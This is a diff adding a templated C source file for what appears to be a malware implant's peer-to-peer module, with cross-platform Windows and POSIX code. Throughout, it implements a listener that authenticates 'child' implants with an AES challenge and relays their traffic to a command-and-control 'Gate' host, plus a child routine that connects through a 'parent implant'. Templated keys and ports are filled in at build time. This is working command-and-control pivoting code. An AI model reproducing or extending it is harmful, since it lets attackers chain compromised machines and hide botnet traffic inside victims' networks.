@@ -1,0 +1,258 @@
+#include "mod_p2p.h"
+#include "c2_aes.h"
+#include "hotpatch.h"
+
+#include <string.h>
+#include <stdlib.h>
+#include <stdio.h>
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#pragma comment(lib, "ws2_32.lib")
+#else
+#include <unistd.h>
+#include <pthread.h>
+#include <sys/select.h>
+#endif
+
+{% if p2p_peer_key_bytes %}
+static const uint8_t _p2p_key[16] = { {{ p2p_peer_key_bytes }} };
+{% endif %}
+
+#define P2P_MAGIC "PRVK"
+
+/* ── tcp connect helper ────────────────────────────────────────────────── */
+
+static int _p2p_tcp_connect(const char *host, int port) {
+    char ps[8];
+    snprintf(ps, sizeof(ps), "%d", port);
+    struct addrinfo hints, *res;
+    memset(&hints, 0, sizeof(hints));
+    hints.ai_family   = AF_UNSPEC;
+    hints.ai_socktype = SOCK_STREAM;
+    if (getaddrinfo(host, ps, &hints, &res) != 0) return -1;
+#ifdef _WIN32
+    SOCKET s = socket(res->ai_family, SOCK_STREAM, IPPROTO_TCP);
+    if (s == INVALID_SOCKET) { freeaddrinfo(res); return -1; }
+    if (connect(s, res->ai_addr, (int)res->ai_addrlen) != 0) {
+        freeaddrinfo(res); closesocket(s); return -1;
+    }
+    freeaddrinfo(res);
+    return (int)s;
+#else
+    int s = socket(res->ai_family, SOCK_STREAM, 0);
+    if (s < 0) { freeaddrinfo(res); return -1; }
+    if (connect(s, res->ai_addr, res->ai_addrlen) != 0) {
+        freeaddrinfo(res); close(s); return -1;
+    }
+    freeaddrinfo(res);
+    return s;
+#endif
+}
+
+/* ── peer auth ──────────────────────────────────────────────────────────
+ * Protocol:
+ *   client → server : "PRVK" + 16-byte random nonce
+ *   server → client : AES-128-ECB(peer_key, nonce)   [16 bytes]
+ *   client verifies by computing the same value locally
+ */
+
+static int _p2p_auth_server(int fd) {
+    char magic[4];
+    if (recv(fd, magic, 4, MSG_WAITALL) != 4) return 0;
+    if (memcmp(magic, P2P_MAGIC, 4) != 0) return 0;
+
+    uint8_t nonce[16];
+    if (recv(fd, (char *)nonce, 16, MSG_WAITALL) != 16) return 0;
+
+    uint8_t resp[16];
+    memcpy(resp, nonce, 16);
+    aes128_ecb_encrypt_block(_p2p_key, resp);
+    send(fd, (const char *)resp, 16, 0);
+    return 1;
+}
+
+static int _p2p_auth_client(int fd) {
+    uint8_t nonce[16];
+    for (int i = 0; i < 16; i++)
+        nonce[i] = (uint8_t)(rand() & 0xff);
+
+    send(fd, P2P_MAGIC, 4, 0);
+    send(fd, (const char *)nonce, 16, 0);
+
+    uint8_t expected[16];
+    memcpy(expected, nonce, 16);
+    aes128_ecb_encrypt_block(_p2p_key, expected);
+
+    uint8_t resp[16];
+    if (recv(fd, (char *)resp, 16, MSG_WAITALL) != 16) return 0;
+    return (memcmp(resp, expected, 16) == 0);
+}
+
+/* ── bidirectional raw byte proxy ───────────────────────────────────── */
+
+struct _p2p_proxy_pair { int a; int b; };
+
+#ifdef _WIN32
+static DWORD WINAPI _p2p_proxy_thread(LPVOID arg) {
+    struct _p2p_proxy_pair *p = (struct _p2p_proxy_pair *)arg;
+    SOCKET a = (SOCKET)(uintptr_t)p->a;
+    SOCKET b = (SOCKET)(uintptr_t)p->b;
+    free(p);
+
+    char buf[4096];
+    while (1) {
+        fd_set fds;
+        FD_ZERO(&fds);
+        FD_SET(a, &fds);
+        FD_SET(b, &fds);
+        if (select(0, &fds, NULL, NULL, NULL) <= 0) break;
+        if (FD_ISSET(a, &fds)) {
+            int n = recv(a, buf, (int)sizeof(buf), 0);
+            if (n <= 0) break;
+            send(b, buf, n, 0);
+        }
+        if (FD_ISSET(b, &fds)) {
+            int n = recv(b, buf, (int)sizeof(buf), 0);
+            if (n <= 0) break;
+            send(a, buf, n, 0);
+        }
+    }
+    closesocket(a);
+    closesocket(b);
+    return 0;
+}
+#else
+static void *_p2p_proxy_thread(void *arg) {
+    struct _p2p_proxy_pair *p = (struct _p2p_proxy_pair *)arg;
+    int a = p->a, b = p->b;
+    free(p);
+
+    char buf[4096];
+    while (1) {
+        fd_set fds;
+        FD_ZERO(&fds);
+        FD_SET(a, &fds);
+        FD_SET(b, &fds);
+        int maxfd = (a > b ? a : b) + 1;
+        if (select(maxfd, &fds, NULL, NULL, NULL) <= 0) break;
+        if (FD_ISSET(a, &fds)) {
+            int n = recv(a, buf, (int)sizeof(buf), 0);
+            if (n <= 0) break;
+            send(b, buf, n, 0);
+        }
+        if (FD_ISSET(b, &fds)) {
+            int n = recv(b, buf, (int)sizeof(buf), 0);
+            if (n <= 0) break;
+            send(a, buf, n, 0);
+        }
+    }
+    close(a);
+    close(b);
+    return NULL;
+}
+#endif
+
+static void _p2p_spawn_proxy(int child_fd, int gate_fd) {
+    struct _p2p_proxy_pair *p = malloc(sizeof(*p));
+    if (!p) return;
+    p->a = child_fd;
+    p->b = gate_fd;
+#ifdef _WIN32
+    CreateThread(NULL, 0, _p2p_proxy_thread, p, 0, NULL);
+#else
+    pthread_t t;
+    pthread_create(&t, NULL, _p2p_proxy_thread, p);
+    pthread_detach(t);
+#endif
+}
+
+/* ── parent: connect to Gate on behalf of a child ───────────────────── */
+
+static int _p2p_connect_to_gate(void) {
+    return _p2p_tcp_connect((const char *)g_hp.c2_host, g_hp.c2_port);
+}
+
+{% if p2p_listen_port %}
+/* ── parent mode: P2P listener ──────────────────────────────────────── */
+
+#ifdef _WIN32
+static DWORD WINAPI _p2p_listen_thread(LPVOID arg) {
+    (void)arg;
+    SOCKET srv = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (srv == INVALID_SOCKET) return 0;
+#else
+static void *_p2p_listen_thread(void *arg) {
+    (void)arg;
+    int srv = socket(AF_INET, SOCK_STREAM, 0);
+    if (srv < 0) return NULL;
+#endif
+
+    { int opt = 1; setsockopt(srv, SOL_SOCKET, SO_REUSEADDR, (const char *)&opt, sizeof(opt)); }
+
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family      = AF_INET;
+    sa.sin_addr.s_addr = INADDR_ANY;
+    sa.sin_port        = htons({{ p2p_listen_port }});
+
+    if (bind(srv, (struct sockaddr *)&sa, sizeof(sa)) != 0) goto done;
+    listen(srv, 16);
+
+    while (1) {
+#ifdef _WIN32
+        SOCKET client = accept(srv, NULL, NULL);
+        if (client == INVALID_SOCKET) continue;
+        if (!_p2p_auth_server((int)client)) { closesocket(client); continue; }
+        int gate_fd = _p2p_connect_to_gate();
+        if (gate_fd < 0) { closesocket(client); continue; }
+        _p2p_spawn_proxy((int)client, gate_fd);
+#else
+        int client = accept(srv, NULL, NULL);
+        if (client < 0) continue;
+        if (!_p2p_auth_server(client)) { close(client); continue; }
+        int gate_fd = _p2p_connect_to_gate();
+        if (gate_fd < 0) { close(client); continue; }
+        _p2p_spawn_proxy(client, gate_fd);
+#endif
+    }
+
+done:
+#ifdef _WIN32
+    closesocket(srv);
+    return 0;
+#else
+    close(srv);
+    return NULL;
+#endif
+}
+
+void p2p_listener_start(void) {
+#ifdef _WIN32
+    CreateThread(NULL, 0, _p2p_listen_thread, NULL, 0, NULL);
+#else
+    pthread_t t;
+    pthread_create(&t, NULL, _p2p_listen_thread, NULL);
+    pthread_detach(t);
+#endif
+}
+{% endif %}
+
+{% if p2p_parent_host %}
+/* ── child mode: connect through parent implant ─────────────────────── */
+
+int p2p_child_connect(void) {
+    int fd = _p2p_tcp_connect("{{ p2p_parent_host }}", {{ p2p_parent_port }});
+    if (fd < 0) return -1;
+    if (!_p2p_auth_client(fd)) {
+#ifdef _WIN32
+        closesocket((SOCKET)(uintptr_t)fd);
+#else
+        close(fd);
+#endif
+        return -1;
+    }
+    return fd;
+}
+{% endif %}
